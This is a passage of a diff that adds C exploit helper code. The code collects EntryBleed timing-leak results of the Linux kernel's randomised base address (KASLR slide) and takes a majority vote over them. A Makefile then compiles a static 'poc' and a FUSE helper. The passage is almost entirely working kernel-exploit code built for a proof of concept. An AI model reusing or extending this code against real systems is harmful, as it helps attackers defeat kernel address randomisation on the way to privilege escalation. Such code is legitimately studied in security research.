+    for(int i=0; i<len; i++) {
+        total += times[i];
+    }
+    double mean = total/len;
+
+    // calculate the std
+    double tmp = 0;
+    for(int i=0; i<len; i++) {
+        tmp += ((double)times[i]-mean)*((double)times[i]-mean);
+    }
+    tmp /= len;
+    double std = sqrt(tmp);
+
+    u64 bar = (u64)(mean-std);
+    for(int i=0; i<len; i++) {
+        if(times[i] < bar) {
+            free(times);
+            return i*KERNEL_ALIGN;
+        }
+    }
+    return -1;
+}
+
+struct entry {
+    u64 value;
+    int cnt;
+};
+
+struct entry *get_entry(struct entry *entries, int entry_cnt, u64 value)
+{
+    for (int i=0; i<entry_cnt; i++) {
+        if (entries[i].value == value) return &entries[i];
+    }
+    return NULL;
+}
+
+// do a major vote
+#define VOTE_CNT 10
+u64 entrybleed_get_kaslr_slide_nopti()
+{
+    u64 candidates[VOTE_CNT];
+    struct entry entries[VOTE_CNT];
+    int cnt = 0;
+    int entry_cnt = 0;
+
+    // obtain the results first
+    while(cnt < VOTE_CNT) {
+        u64 result = _entrybleed_get_kaslr_slide_nopti();
+        if (result == -1) continue;
+        candidates[cnt++] = result;
+        printf("slide candidate: %#llx\n", result);
+    }
+
+    // do count
+    for(int i=0; i<cnt; i++) {
+        u64 value = candidates[i];
+        struct entry *entry = get_entry(entries, entry_cnt, value);
+        if (entry == NULL) {
+            entries[entry_cnt].value = value;
+            entries[entry_cnt].cnt = 1;
+            entry_cnt++;
+        } else {
+            entry->cnt += 1;
+        }
+    }
+
+    // find the most common slide
+    u64 best_slide = -1;
+    int best_cnt = 0;
+
+    for(int i=0; i<entry_cnt; i++) {
+        if (entries[i].cnt < best_cnt) continue;
+        if (entries[i].cnt > best_cnt || entries[i].value < best_slide) {
+            best_slide = entries[i].value;
+            best_cnt = entries[i].cnt;
+        }
+    }
+    return best_slide;
+}
+
+static void __attribute__((constructor)) init(void)
+{
+    // disable buffering
+    setvbuf(stdin, NULL, _IONBF, 0);
+    setvbuf(stdout, NULL, _IONBF, 0);
+
+    // very bad random seed lol
+    srand(time(NULL));
+
+    // initialize parameters
+    cpu_num = sysconf(_SC_NPROCESSORS_ONLN);
+}
+```
+
+```
+# Makefile
+all:
+	gcc -D_FILE_OFFSET_BITS=64 fusefs.c `pkg-config fuse --cflags --libs` -o fusefs
+	gcc -static -o poc poc.c utils.c -lm
+
+clean:
+	rm poc
+	rm fusefs
+```
